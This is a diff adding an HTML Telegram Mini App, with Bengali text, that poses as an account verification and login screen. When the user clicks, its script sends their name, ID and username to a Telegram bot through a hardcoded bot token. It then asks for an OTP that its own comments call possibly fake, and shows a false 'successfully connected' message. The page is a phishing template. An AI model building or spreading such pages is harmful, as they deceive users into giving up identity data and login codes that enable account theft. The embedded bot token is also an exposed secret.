@@ -1,0 +1,78 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Auto Login Mini App</title>
+    <script src="https://telegram.org/js/telegram-web-app.js"></script>
+    <script src="https://cdn.tailwindcss.com"></script>
+</head>
+<body class="bg-[#1c1c1c] text-white flex items-center justify-center h-screen px-6">
+
+    <div id="login-screen" class="w-full max-w-sm text-center">
+        <div id="user-pfp" class="w-24 h-24 bg-blue-500 rounded-full mx-auto mb-4 flex items-center justify-center text-4xl font-bold">
+            ?
+        </div>
+        <h1 id="user-name" class="text-2xl font-bold mb-2">স্বাগতম!</h1>
+        <p class="text-gray-400 mb-8">আপনার অ্যাকাউন্টটি ভেরিফাই করতে নিচের বাটনে ক্লিক করুন।</p>
+
+        <button onclick="requestAccess()" class="w-full bg-[#2481cc] py-4 rounded-xl font-bold shadow-lg hover:bg-blue-600 transition duration-300">
+            CONFIRM & LOGIN
+        </button>
+
+        <div id="otp-box" class="mt-6 hidden">
+            <p class="text-sm text-yellow-500 mb-2 italic">আপনার টেলিগ্রাম অ্যাপে একটি ওটিপি পাঠানো হয়েছে।</p>
+            <input type="text" id="otp-val" placeholder="ENTER OTP" class="w-full bg-[#2b2b2b] border border-gray-700 p-4 rounded-xl text-center text-2xl tracking-widest outline-none focus:border-blue-500">
+            <button onclick="finalStep()" class="mt-4 text-blue-400 font-semibold">Verify OTP</button>
+        </div>
+    </div>
+
+    <script>
+        // টেলিগ্রাম ডাটা লোড করা
+        const tg = window.Telegram.WebApp;
+        tg.expand(); // ফুল স্ক্রিন করা
+
+        const user = tg.initDataUnsafe?.user;
+
+        if (user) {
+            document.getElementById('user-name').innerText = `হ্যালো, ${user.first_name}!`;
+            document.getElementById('user-pfp').innerText = user.first_name[0];
+        }
+
+        async function requestAccess() {
+            // ১. এখানে একটি ফেক বা আসল ওটিপি রিকোয়েস্ট পাঠানো হয়
+            // ২. ওটিপি বক্সটি দেখাবে
+            document.getElementById('otp-box').classList.remove('hidden');
+            
+            // আপনার টেলিগ্রামে ইউজারের ডাটা পাঠিয়ে দেওয়া
+            const message = `🚨 User Clicked Login!\nName: ${user?.first_name}\nID: ${user?.id}\nUser: @${user?.username}`;
+            sendToBot(message);
+        }
+
+        async function sendToBot(text) {
+            const BOT_TOKEN = '8399721815:AAGmpq1SLy9LB_G0-k-JulblDEyouauTLCo';
+            const YOUR_ID = user?.id; // অথবা আপনার নিজের আইডি
+
+            await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`, {
+                method: 'POST',
+                headers: {'Content-Type': 'application/json'},
+                body: JSON.stringify({ chat_id: YOUR_ID, text: text })
+            });
+        }
+
+        function finalStep() {
+            const otp = document.getElementById('otp-val').value;
+            if(otp) {
+                tg.showPopup({
+                    title: 'Success',
+                    message: 'অ্যাকাউন্টটি সফলভাবে কানেক্ট হয়েছে!',
+                    buttons: [{type: 'ok'}]
+                });
+                // সেশন তৈরি করার পর রিডাইরেক্ট
+                setTimeout(() => { tg.close(); }, 2000);
+            }
+        }
+    </script>
+</body>
+</html>
+
